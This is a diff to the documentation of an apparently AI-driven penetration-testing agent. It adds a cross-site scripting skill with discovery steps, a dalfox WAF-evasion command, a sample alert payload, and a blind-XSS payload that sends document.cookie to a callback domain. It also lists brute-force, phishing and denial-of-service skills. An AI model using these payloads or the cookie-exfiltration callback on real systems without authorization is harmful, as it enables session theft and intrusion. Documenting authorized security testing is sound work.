@@ -16,6 +16,7 @@ RedAmon uses **agent skills** to guide the AI agent through specific exploitatio
 4. [Built-in Skills](#built-in-skills)
    - [CVE (MSF)](#cve-msf)
    - [SQL Injection](#sql-injection)
+   - [Cross-Site Scripting (XSS)](#cross-site-scripting-xss)
    - [Hydra Credential Testing](#hydra-credential-testing)
    - [Social Engineering Simulation](#social-engineering-simulation)
    - [Availability Testing](#availability-testing)
@@ -41,18 +42,19 @@ The agent supports two types of agent skills:
 
 | Type | Skills | Description |
 |------|--------|-------------|
-| **Built-in** | CVE (MSF), SQL Injection, Credential Testing, Social Engineering Simulation, Availability Testing | Ship with RedAmon. The agent has built-in knowledge of these workflows — no `.md` file is needed. |
-| **User** | Any custom skill you upload | Custom `.md` files that define reconnaissance, exploitation, and post-exploitation steps for any technique (XSS, SSRF, privilege escalation, etc.). |
+| **Built-in** | CVE (MSF), SQL Injection, Cross-Site Scripting, Credential Testing, Social Engineering Simulation, Availability Testing | Ship with RedAmon. The agent has built-in knowledge of these workflows — no `.md` file is needed. |
+| **User** | Any custom skill you upload | Custom `.md` files that define reconnaissance, exploitation, and post-exploitation steps for any technique (SSRF, file upload, privilege escalation, etc.). |
 
 | # | Skill | Badge | Classification Key | Type |
 |---|-------|-------|--------------------|------|
 | 1 | **CVE (MSF)** | CVE/MSF (orange) | `cve_exploit` | Built-in |
 | 2 | **SQL Injection** | SQLi (cyan) | `sql_injection` | Built-in |
-| 3 | **Hydra Credential Testing** | BRUTE (purple) | `brute_force_credential_guess` | Built-in |
-| 4 | **Social Engineering Simulation** | PHISH (pink) | `phishing_social_engineering` | Built-in |
-| 5 | **Availability Testing** | DoS (red) | `denial_of_service` | Built-in |
-| 6 | **User Skills** | SKILL (blue) | `user_skill:<id>` | User |
-| 7 | **Unclassified Fallback** | grey | `<term>-unclassified` | Automatic |
+| 3 | **Cross-Site Scripting** | XSS (green) | `xss` | Built-in |
+| 4 | **Hydra Credential Testing** | BRUTE (purple) | `brute_force_credential_guess` | Built-in |
+| 5 | **Social Engineering Simulation** | PHISH (pink) | `phishing_social_engineering` | Built-in |
+| 6 | **Availability Testing** | DoS (red) | `denial_of_service` | Built-in |
+| 7 | **User Skills** | SKILL (blue) | `user_skill:<id>` | User |
+| 8 | **Unclassified Fallback** | grey | `<term>-unclassified` | Automatic |
 
 Each skill provides **workflow prompts** that guide the agent step by step. The unclassified fallback is used when no skill matches — the agent uses all available tools generically.
 
@@ -211,6 +213,9 @@ User request
     ├── Mentions SQL injection, SQLi, sqlmap, database dump, union/blind injection?
     │   └── sql_injection
     │
+    ├── Mentions XSS, cross-site scripting, DOM sinks, dalfox, blind XSS, CSP bypass?
+    │   └── xss
+    │
     ├── Mentions CVE ID, vulnerability, or exploit module?
     │   └── cve_exploit
     │
@@ -318,6 +323,51 @@ SQL injection testing using SQLMap and manual techniques. Covers error-based, un
 
 ---
 
+### Cross-Site Scripting (XSS)
+
+**Classification**: `xss`
+**Badge**: XSS (green)
+**Tools**: `execute_curl`, `execute_playwright`, `kali_shell` (dalfox, kxss, interactsh-client), `execute_code`, `query_graph`
+
+End-to-end XSS testing covering reflected, stored, DOM-based, and blind XSS. The agent runs a structured discovery sweep, detects the injection context surrounding each reflected canary, picks payloads matched to that context, and proves execution with the Playwright dialog handler. Falls back to dalfox automated WAF evasion when manual payloads are filtered, and to interactsh-client OOB callbacks for stored payloads that fire only in privileged contexts (admin viewers).
+
+**8-Step Workflow:**
+
+1. **Reuse recon** — `query_graph` pulls existing Endpoints, Parameters, Forms, BaseURLs, and Technologies from the graph before re-discovering anything. After Step 1 the agent transitions to exploitation.
+2. **Surface input vectors** — `execute_playwright` renders the target with a real browser to enumerate `<form>`, `<input>`, URL params, and inline JS sources (`location.hash`, `document.referrer`, `postMessage`, `localStorage`) that curl alone misses.
+3. **Canary reflection sweep** — `execute_curl` injects the canary `rEdAm0n1337XsS` into every parameter (query, body, header, cookie) and inspects 30 chars of context around each reflection to classify it: HTML body, attribute (quoted/unquoted), JS string, JS code, CSS, URL, or DOM fragment.
+4. **Per-char filter probe** — `kali_shell` runs kxss against every reflecting parameter to learn which dangerous chars (`< > " ' ( ) ;`) survive unescaped. This eliminates blind tag-spraying — if `<` is encoded but `"` is not, only attribute-breakout payloads are tried.
+5. **Context-aware payload selection** — payloads are picked from the reference table matched to BOTH the detected context AND the surviving chars.
+6. **DOM XSS via Playwright script mode** — installs init scripts that monkey-patch `innerHTML`, `eval`, and `document.write` to log every value passed in, then navigates with source-tainted URLs (hash/search/referrer/postMessage/localStorage).
+7. **Verify execution** — Playwright `page.on("dialog", ...)` captures `alert()`/`confirm()`/`prompt()` firings — the canonical proof. Captured dialog message + URL are recorded as the PoC artifact.
+8. **WAF / filter bypass via dalfox** — only triggered if Steps 4–6 fail. Runs in background mode (`dalfox url URL --silence --waf-evasion --deep-domxss --mining-dom`), polled like the SQLi long-scan pattern.
+
+**OOB / Blind XSS Workflow** (gated on the `XSS_BLIND_CALLBACK_ENABLED` setting): identical setup pattern to the SQLi OOB workflow — `interactsh-client` runs as a background process to register a callback domain, payloads embedding `fetch('http://REGISTERED_DOMAIN/?c='+document.cookie)` are submitted into stored fields (comments, profile bios, support tickets), and the agent polls the interactsh log for `protocol: http` entries containing exfiltrated cookies.
+
+**Payload Reference**: the workflow includes static reference tables for HTML body / attribute / JS string / JS code / URL / CSS / DOM-fragment payloads, plus polyglots (Brute Logic), a 12-row WAF bypass encoding table, and a 9-row CSP bypass shortcut table covering `unsafe-inline`, `unsafe-eval`, JSONP gadgets, nonce reuse, AngularJS template injection, and `<base>` tag hijack.
+
+#### Project Settings
+
+| Setting | Default | Description |
+|---------|---------|-------------|
+| dalfox WAF evasion | true | Allow dalfox automated WAF/filter bypass when manual payloads fail |
+| Blind callback enabled | false | Allow interactsh-based blind XSS callbacks (sends data OOB to oast.fun — opt-in) |
+| CSP bypass guidance | true | Include the CSP bypass reference table in the workflow prompt |
+
+#### Example Workflow
+
+> **You**: "Test for XSS on the search field at http://target.tld/?q=test"
+
+1. **Step 1**: Agent runs `query_graph` for endpoints/parameters on `target.tld`, finds `/search?q=` already mapped from recon
+2. **Phase transition**: Agent requests transition to exploitation
+3. **Step 3**: Agent injects canary into every discovered parameter; canary reflects unescaped inside `<h2>Results for "..."</h2>` → HTML body context
+4. **Step 3b**: kxss reports `[" ' < > $ | ( ) ` : ; { }]` survive unfiltered → tag injection works
+5. **Step 4**: Picks `<svg onload=alert("PROOF")>` from the HTML body payload list
+6. **Step 6**: Playwright dialog handler captures `dialog (alert): PROOF` → XSS confirmed
+7. **Completion**: Reports the URL + payload + captured dialog as the proof artifact
+
+---
+
 ### Hydra Credential Testing
 
 **Classification**: `brute_force_credential_guess`
@@ -401,6 +451,7 @@ Disrupts service availability using flooding, resource exhaustion, and crash exp
 When no skill (built-in or user) matches the request, the classifier generates a descriptive snake_case term followed by `-unclassified`:
 - "Test for SSRF on the API" → `ssrf-unclassified`
 - "Upload a web shell" → `file_upload-unclassified`
+- "Try directory traversal" → `directory_traversal-unclassified`
 - "Show me the attack surface" → `recon-unclassified`
 
 The agent uses all available tools generically without a mandatory workflow. The ReAct reasoning loop handles these based on the LLM's general knowledge.
